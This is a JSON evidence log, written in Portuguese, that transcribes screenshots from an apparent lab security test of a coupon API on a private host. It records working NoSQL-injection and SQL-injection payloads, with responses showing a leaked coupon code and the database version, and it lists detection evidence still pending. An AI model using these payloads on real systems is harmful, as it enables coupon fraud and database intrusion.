@@ -1,0 +1,120 @@
+{
+  "evidence_type": "transcription_of_application_request_response_screenshots",
+  "organized_on": "2026-11-09",
+  "sequence_note": "Ordem funcional fornecida pelo executor. Date mostra horario da resposta em GMT/UTC, em tentativas distintas. A ordem das imagens nao e cronologica.",
+  "target": "http://192.168.1.5:8888",
+  "application_evidence": true,
+  "siem_detection_evidence_pending": true,
+  "steps": [
+    {
+      "order": 1,
+      "screenshot": "2026-11-09-01-validacao-codigo-500.png",
+      "provenance": "Corpo e resultado transcritos dos campos legiveis do anexo original.",
+      "request": {
+        "method": "POST",
+        "endpoint": "/community/api/v2/coupon/validate-coupon",
+        "body": {
+          "coupon_code": "bingus"
+        }
+      },
+      "response": {
+        "status": 500,
+        "date_header_normalized": "2026-11-09T19:54:05Z",
+        "body": {}
+      },
+      "finding": "Codigo arbitrario retornou erro de servidor. Evidencia do comportamento inicial."
+    },
+    {
+      "order": 2,
+      "screenshot": "2026-11-09-02-nosql-cupom-200.png",
+      "provenance": "Corpo e resultado transcritos dos campos legiveis do anexo original.",
+      "request": {
+        "method": "POST",
+        "endpoint": "/community/api/v2/coupon/validate-coupon",
+        "body": {
+          "coupon_code": {
+            "$ne": null
+          }
+        }
+      },
+      "response": {
+        "status": 200,
+        "date_header_normalized": "2026-11-09T19:24:57Z",
+        "body": {
+          "coupon_code": "TRAC075",
+          "amount": "75",
+          "CreatedAt": "2026-10-19T16:52:38.494Z"
+        }
+      },
+      "finding": "Operador NoSQL fornecido no lugar do codigo resultou no retorno de um cupom."
+    },
+    {
+      "order": 3,
+      "screenshot": "2026-11-09-03-aplicacao-codigo-inexistente.png",
+      "provenance": "Corpo e resultado transcritos dos campos legiveis do anexo original.",
+      "request": {
+        "method": "POST",
+        "endpoint": "/workshop/api/shop/apply_coupon",
+        "body": {
+          "coupon_code": "bingus",
+          "amount": 75
+        }
+      },
+      "response": {
+        "status": 400,
+        "date_header_normalized": "2026-11-09T19:53:14Z",
+        "body": {
+          "message": "Coupon not found"
+        }
+      },
+      "finding": "Controle com codigo inexistente no endpoint de aplicacao."
+    },
+    {
+      "order": 4,
+      "screenshot": "2026-11-09-04-cupom-ja-utilizado.png",
+      "provenance": "Corpo e resultado transcritos dos campos legiveis do anexo original.",
+      "request": {
+        "method": "POST",
+        "endpoint": "/workshop/api/shop/apply_coupon",
+        "body": {
+          "coupon_code": "TRAC075",
+          "amount": 75
+        }
+      },
+      "response": {
+        "status": 400,
+        "date_header_normalized": "2026-11-09T19:55:01Z",
+        "body": {
+          "message": "TRAC075 Coupon code is already claimed by you!! Please try with another coupon code"
+        }
+      },
+      "finding": "Bloqueio de cupom ja utilizado. Primeiro resgate bem-sucedido informado pelo executor, conforme o relato da rodada."
+    },
+    {
+      "order": 5,
+      "screenshot": "2026-11-09-05-sql-version.png",
+      "provenance": "Corpo e resultado transcritos dos campos legiveis do anexo original.",
+      "request": {
+        "method": "POST",
+        "endpoint": "/workshop/api/shop/apply_coupon",
+        "body": {
+          "coupon_code": "0'; Select version() --+",
+          "amount": 75
+        }
+      },
+      "response": {
+        "status": 400,
+        "date_header_normalized": "2026-11-09T19:27:28Z",
+        "excerpt": "PostgreSQL 14.24 (Debian 14.24-1.pgdg13+2) ... Coupon code is already claimed by you!! Please try with another coupon code",
+        "excerpt_complete": false
+      },
+      "finding": "Retorno da identificacao do PostgreSQL como resultado da consulta injetada. A evidencia registra a identificacao da versao do banco."
+    }
+  ],
+  "pending": [
+    "Captura do primeiro resgate bem-sucedido do cupom",
+    "Alteracao do banco e reutilizacao do mesmo cupom",
+    "Assinaturas e alertas Suricata",
+    "Regras e documentos de alertas Wazuh"
+  ]
+}
